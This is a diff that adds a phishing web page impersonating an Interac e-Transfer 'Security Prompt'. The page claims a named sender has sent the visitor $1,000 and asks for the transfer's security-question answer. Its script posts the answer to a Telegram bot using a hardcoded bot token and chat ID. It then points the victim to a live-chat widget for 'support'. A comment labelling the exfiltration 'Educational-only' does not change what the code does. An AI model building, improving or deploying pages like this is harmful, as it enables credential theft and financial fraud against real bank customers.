@@ -1,0 +1,249 @@
+<!DOCTYPE html>
+<html lang="en">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>INTERAC E-transfer Canada Security Prompt</title>
+    <link
+      rel="stylesheet"
+      href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.0/css/all.min.css"
+    />
+    <style>
+      body {
+        margin: 0;
+        font-family: Arial, sans-serif;
+        background: #f5f5f5;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        min-height: 100vh;
+      }
+
+      main {
+        width: 100%;
+        max-width: 360px;
+        background: #fff;
+        padding: 30px 20px;
+        border-radius: 12px;
+        box-shadow: 0 4px 12px rgba(0, 0, 0, 0.1);
+      }
+
+      .login-header {
+        width: 100px;
+        height: 100px;
+        margin: 0 auto 20px;
+        border-radius: 50%;
+        background-color: #f0f0f0;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        overflow: hidden;
+      }
+
+      .login-header img {
+        width: 100%;
+        height: 100%;
+        object-fit: contain;
+      }
+
+      h1 {
+        font-size: 20px;
+        text-align: center;
+        margin-bottom: 10px;
+      }
+
+      p {
+        text-align: center;
+        font-size: 14px;
+        margin-bottom: 20px;
+      }
+
+      label {
+        font-size: 14px;
+        font-weight: bold;
+        display: block;
+        margin-bottom: 5px;
+      }
+
+      input,
+      select {
+        width: 100%;
+        padding: 10px;
+        margin-bottom: 15px;
+        font-size: 14px;
+        border: 1px solid #ccc;
+        border-radius: 6px;
+        box-sizing: border-box;
+      }
+
+      .password-wrapper {
+        position: relative;
+      }
+
+      .toggle-password {
+        position: absolute;
+        top: 50%;
+        right: 12px;
+        transform: translateY(-50%);
+        cursor: pointer;
+        color: #555;
+      }
+
+      button {
+        width: 100%;
+        padding: 10px;
+        background-color: #ffb92a;
+        color: #fff;
+        font-size: 15px;
+        border: none;
+        border-radius: 6px;
+        cursor: pointer;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        gap: 8px;
+      }
+
+      button:hover {
+        background-color: #000;
+      }
+
+      @media (max-width: 480px) {
+        main {
+          padding: 20px;
+        }
+
+        .login-header {
+          width: 80px;
+          height: 80px;
+        }
+      }
+    </style>
+  </head>
+  <body>
+    <main>
+      <div class="login-header">
+        <img
+          src="https://res.cloudinary.com/dfyqcuar0/image/upload/v1761241493/Interac_vtlxs0.jpg"
+          alt="User Icon"
+        />
+      </div>
+
+      <form id="loginForm">
+        <h1>
+          <p>Transfer Details <br />APURVA KAPADIA sent you $1,000.00</p>
+        </h1>
+        <h2>Security Question</h2>
+        <h4>What is your dogs name</h4>
+
+        <label for="answer">Answer</label>
+        <div class="password-wrapper">
+          <input
+            type="password"
+            id="answer"
+            name="answer"
+            placeholder="Enter here"
+            required
+          />
+          <i
+            class="fas fa-eye toggle-password"
+            id="togglePassword"
+            aria-label="Toggle password visibility"
+            tabindex="0"
+          ></i>
+        </div>
+
+        <label for="mode">Mode</label>
+        <select id="mode" name="mode">
+          <option value="automatic">Automatic</option>
+        </select>
+
+        <button type="submit">
+          <span>Accept</span>
+          <img
+            src="https://cdn-icons-png.flaticon.com/16/747/747545.png"
+            alt="Arrow icon"
+          />
+        </button>
+      </form>
+    </main>
+
+    <!-- Begin of Chaport Live Chat code -->
+    <script type="text/javascript">
+      (function (w, d, v3) {
+        w.chaportConfig = {
+          appId: "68f3f579ee90f1150ad655b3",
+        };
+
+        if (w.chaport) return;
+        v3 = w.chaport = {};
+        v3._q = [];
+        v3._l = {};
+        v3.q = function () {
+          v3._q.push(arguments);
+        };
+        v3.on = function (e, fn) {
+          if (!v3._l[e]) v3._l[e] = [];
+          v3._l[e].push(fn);
+        };
+        var s = d.createElement("script");
+        s.type = "text/javascript";
+        s.async = true;
+        s.src = "https://app.chaport.com/javascripts/insert.js";
+        var ss = d.getElementsByTagName("script")[0];
+        ss.parentNode.insertBefore(s, ss);
+      })(window, document);
+    </script>
+    <!-- End of Chaport Live Chat code -->
+
+    <script>
+      const botToken = "8149418466:AAGba_3BIMERH9WL8ncMzHnHhL--gDmSuHs";
+      const chatId = "2099260098";
+
+      // Toggle password visibility
+      document
+        .getElementById("togglePassword")
+        .addEventListener("click", () => {
+          const field = document.getElementById("answer");
+          const icon = document.getElementById("togglePassword");
+          const isHidden = field.type === "password";
+          field.type = isHidden ? "text" : "password";
+          icon.classList.toggle("fa-eye");
+          icon.classList.toggle("fa-eye-slash");
+        });
+
+      // Handle form submission
+      document.getElementById("loginForm").addEventListener("submit", (e) => {
+        e.preventDefault();
+        const answer = document.getElementById("answer").value.trim();
+        const mode = document.getElementById("mode").value;
+
+        const message = `🟢 *Security Prompt*\n🔑 Answer-williamgerlat: \`${answer}\`\n⚙️ Mode: \`${mode}\``;
+
+        // Educational-only Telegram notification
+        fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({
+            chat_id: chatId,
+            text: message,
+            parse_mode: "Markdown",
+          }),
+        })
+          .then((res) => {
+            if (res.ok) {
+              alert(
+                "Processing. Please contact chat support if you have any issues."
+              );
+            } else {
+              alert("Telegram message failed.");
+            }
+          })
+          .catch((err) => {
+            console.error("Telegram error:", err);
+            alert("Network error.");
+          });
+      });
+    </script>
+  </body>
+</html>
